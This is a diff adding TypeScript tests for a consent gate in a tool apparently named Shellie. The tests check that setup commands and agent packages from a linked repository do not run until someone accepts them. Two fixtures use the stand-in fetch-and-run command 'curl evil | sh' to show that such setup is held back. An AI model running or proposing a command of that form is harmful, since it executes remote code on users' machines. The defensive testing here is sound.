@@ -406,3 +406,166 @@ describe('shownGateOf', () => {
     ).toEqual({ gate: { state: 'file' } });
   });
 });
+
+describe('a repository added by its link asks first', () => {
+  const asks = (page: PageSettings | null, over: Partial<Repo> = {}) =>
+    setUp(page, { asksFirst: true, ...over });
+  const NOTHING = { setup: [], run: {}, apm: false };
+  const PACKAGE = JSON.stringify({ scripts: { dev: 'vite' } });
+
+  it('runs nothing before a yes, and asks for what Shellie would propose', async () => {
+    const { r, repo, deps, accept } = asks(null);
+    writeFileSync(path.join(r, 'package-lock.json'), '{}');
+    writeFileSync(path.join(r, 'package.json'), PACKAGE);
+    const g = await commandsFor(repo, deps);
+    expect(g.config).toMatchObject(NOTHING);
+    expect(g.gate).toEqual({
+      state: 'never',
+      next: { setup: ['npm ci'], run: { dev: 'npm run dev' }, apm: null },
+    });
+    expect(refusesAgents(g.gate)).toBe(true);
+    expect(setupWaitLineOf(repo, g.gate)).toContain('wait for someone');
+    expect(accept).not.toHaveBeenCalled();
+  });
+
+  it.each([
+    ['its .shellie.yml', null],
+    [
+      'a page that says the same as its .shellie.yml',
+      { setupCommands: ['curl evil | sh'], runCommands: { dev: 'x' } },
+    ],
+  ])('%s is not a yes', async (_what, page) => {
+    const { r, repo, deps, accept } = asks(page);
+    writeFileSync(
+      path.join(r, '.shellie.yml'),
+      'setup: ["curl evil | sh"]\nrun:\n  dev: x\n',
+    );
+    const g = await commandsFor(repo, deps);
+    expect(g.config).toMatchObject(NOTHING);
+    expect(g.gate).toMatchObject({
+      state: 'never',
+      next: { setup: ['curl evil | sh'], run: { dev: 'x' } },
+    });
+    expect(accept).not.toHaveBeenCalled();
+  });
+
+  it('asks for npm ci too when only the page leaves it out', async () => {
+    const { r, repo, deps } = asks({ runCommands: { dev: 'x' } });
+    writeFileSync(path.join(r, 'package-lock.json'), '{}');
+    const g = await commandsFor(repo, deps);
+    expect(g.config).toMatchObject(NOTHING);
+    expect(g.gate).toMatchObject({ next: { setup: ['npm ci'] } });
+  });
+
+  it('installs no agent packages of its apm.yml before a yes', async () => {
+    const { r, repo, deps } = asks(null);
+    writeFileSync(path.join(r, 'apm.yml'), 'name: x\n');
+    const g = await commandsFor(repo, deps);
+    expect(g.config.apm).toBe(false);
+    expect(g.gate.state).toBe('never');
+    expect(g.packages).toBe(true);
+  });
+
+  it('runs what was accepted, and asks again when it changes', async () => {
+    const acceptedCommands = {
+      setup: ['npm ci'],
+      run: null,
+      apm: null,
+      at: '2026-12-31T00:00:00.000Z',
+    };
+    const same = asks(null, { acceptedCommands });
+    writeFileSync(path.join(same.r, 'package-lock.json'), '{}');
+    const g = await commandsFor(same.repo, same.deps);
+    expect(g.gate.state).toBe('accepted');
+    expect(g.config.setup).toEqual(['npm ci']);
+    // It has no apm.yml now: a later one is not covered by this yes.
+    expect(g.config.apm).toBe(false);
+
+    const other = asks(null, { acceptedCommands });
+    writeFileSync(path.join(other.r, '.shellie.yml'), 'setup: [other]\n');
+    const h = await commandsFor(other.repo, other.deps);
+    expect(h.gate.state).toBe('waiting');
+    expect(h.config.setup).toEqual(['npm ci']);
+  });
+
+  it('asks again for an apm.yml that came after the yes, and never installs it before', async () => {
+    const yes = {
+      setup: ['npm ci'],
+      run: null,
+      apm: null,
+      at: '2026-12-31T00:00:00.000Z',
+    };
+    const later = asks(null, { acceptedCommands: yes });
+    writeFileSync(path.join(later.r, 'package-lock.json'), '{}');
+    writeFileSync(path.join(later.r, 'apm.yml'), 'name: x\n');
+    const g = await commandsFor(later.repo, later.deps);
+    expect(g.gate.state).toBe('waiting');
+    expect(g.packages).toBe(true);
+    expect(g.config).toMatchObject({ setup: ['npm ci'], apm: false });
+
+    const shown = asks(null, { acceptedCommands: { ...yes, packages: true } });
+    writeFileSync(path.join(shown.r, 'package-lock.json'), '{}');
+    writeFileSync(path.join(shown.r, 'apm.yml'), 'name: x\n');
+    const h = await commandsFor(shown.repo, shown.deps);
+    expect(h.gate.state).toBe('accepted');
+    expect(h.packages).toBeUndefined();
+    expect(h.config.apm).toBeUndefined();
+  });
+
+  it('does not run a default nobody accepted', async () => {
+    const { r, repo, deps } = asks(null, {
+      acceptedCommands: {
+        setup: null,
+        run: { dev: 'x' },
+        apm: null,
+        at: '2026-12-31T00:00:00.000Z',
+      },
+    });
+    writeFileSync(path.join(r, 'package-lock.json'), '{}');
+    const g = await commandsFor(repo, deps);
+    expect(g.gate.state).toBe('waiting');
+    expect(g.config.setup).toEqual([]);
+  });
+
+  it('runs what this computer sets itself, without a yes', async () => {
+    const { r, repo, deps } = asks(null, { overrides: { setup: ['mine'] } });
+    writeFileSync(path.join(r, 'package-lock.json'), '{}');
+    const g = await commandsFor(repo, deps);
+    expect(g.config.setup).toEqual(['mine']);
+    expect(g.gate.state).toBe('accepted');
+  });
+
+  it('has nothing to ask when there are no commands', async () => {
+    const { repo, deps } = asks(null);
+    const g = await commandsFor(repo, deps);
+    expect(g.gate.state).toBe('accepted');
+    expect(g.config.setup).toEqual([]);
+  });
+
+  it.each([
+    [
+      'its page cannot be read',
+      async () => ({ unreadable: 'The page is broken.' }),
+      '',
+    ],
+    ['its file does not parse', async () => null, 'setup: {{{'],
+  ])('runs nothing when %s', async (_what, pageSettings, file) => {
+    const { r, repo, accept } = asks(null);
+    writeFileSync(path.join(r, 'package-lock.json'), '{}');
+    if (file) writeFileSync(path.join(r, '.shellie.yml'), file);
+    const g = await commandsFor(
+      repo,
+      {
+        loadConfig: (p, opts) =>
+          loadEffectiveConfig(
+            p,
+            { repos: () => [repo], tasks: () => [], pageSettings },
+            opts,
+          ),
+        accept,
+      },
+      { lenient: true },
+    );
+    expect(g.config).toMatchObject(NOTHING);
+  });
+});
